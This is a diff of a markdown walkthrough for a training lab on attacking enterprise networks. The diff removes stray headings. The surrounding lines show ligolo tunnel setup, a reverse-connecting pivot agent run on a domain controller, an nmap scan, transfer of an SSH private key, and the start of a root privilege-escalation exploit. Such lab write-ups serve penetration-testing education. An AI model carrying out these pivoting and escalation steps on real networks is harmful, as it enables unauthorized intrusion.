 We will do the same process concept we did setting the original ligolo pivot.
@@ -2862,9 +2599,6 @@ root@monitoring.inlanefreight.local:/root
 ![Figure 101.2 — Lab execution and output verification (Page 101)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p101_02.jpg)
 *_Figure 101.2 — Lab execution and output verification (Page 101)_*
 
-
-
-### Lets confirm download in the dmz01
 
 #### Technical Methodology & Exploit Execution:
 
@@ -2895,9 +2629,6 @@ consistency. *:
 *_Figure 102.4 — Lab execution and output verification (Page 102)_*
 
 
-
-### second internal network (of MGMT01)
-
 Here is the output directory, in it the agent's executable.
 
 Back to dmz01 – lets extract the proxy.gz and set the ligolo interface relevant ip
@@ -2909,7 +2640,6 @@ sudo ip tuntap add user root mode tun ligolo;
 sudo ip link set ligolo up;
 sudo ip route add 172.16.9.0/24 dev ligolo;
 ```
-
 
 
 Now, lets run the proxy in dmz01:
@@ -2924,9 +2654,6 @@ Now, lets run the proxy in dmz01:
 ![Figure 103.3 — Lab execution and output verification (Page 103)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p103_03.jpg)
 *_Figure 103.3 — Lab execution and output verification (Page 103)_*
 
-
-
-### Back on DC01, lets execute the agent
 
 Back on DC01, lets execute the agent:
 .\agent\agent.exe -connect 172.16.8.120:11601 -ignore-cert
@@ -2961,9 +2688,6 @@ network1 (172.16.8.0), and from dmz01 to the internal network2(172.16.9.0).
 *_Figure 104.4 — Lab execution and output verification (Page 104)_*
 
 
-
-### internal network2
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -2987,9 +2711,6 @@ needlessly complex transfers of tools (which often get botched).
 ![Figure 105.3 — Lab execution and output verification (Page 105)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p105_03.jpg)
 *_Figure 105.3 — Lab execution and output verification (Page 105)_*
 
-
-
-### Lets run nmap scan
 
 Lets run nmap scan:
 ```bash
@@ -3026,9 +2747,6 @@ the pwnbox to the MGMT01. *
 *_Figure 106.2 — Lab execution and output verification (Page 106)_*
 
 
-
-### And run 'ls' to confirm flag's existence, and get the flag
-
 When all files are transferred, we will have them on the pwnbox:
 
 *the 'id_rsa' is the original dmz01 key. *
@@ -3063,9 +2781,6 @@ there. *
 ![Figure 107.4 — Lab execution and output verification (Page 107)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p107_04.jpg)
 *_Figure 107.4 — Lab execution and output verification (Page 107)_*
 
-
-
-### session) the command
 
 > **Lab Question (Page 108)**: Escalate privileges to root on the MGMT01 host. Submit the contents of the flag.txt file in the /root directory.
 >
@@ -3103,9 +2818,6 @@ vim exploit-1.c
 ![Figure 108.3 — Lab execution and output verification (Page 108)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p108_03.jpg)
 *_Figure 108.3 — Lab execution and output verification (Page 108)_*
 
-
-
-### and run
 
 enter 'i' for insert mode, and paste the copied c code to the file
 
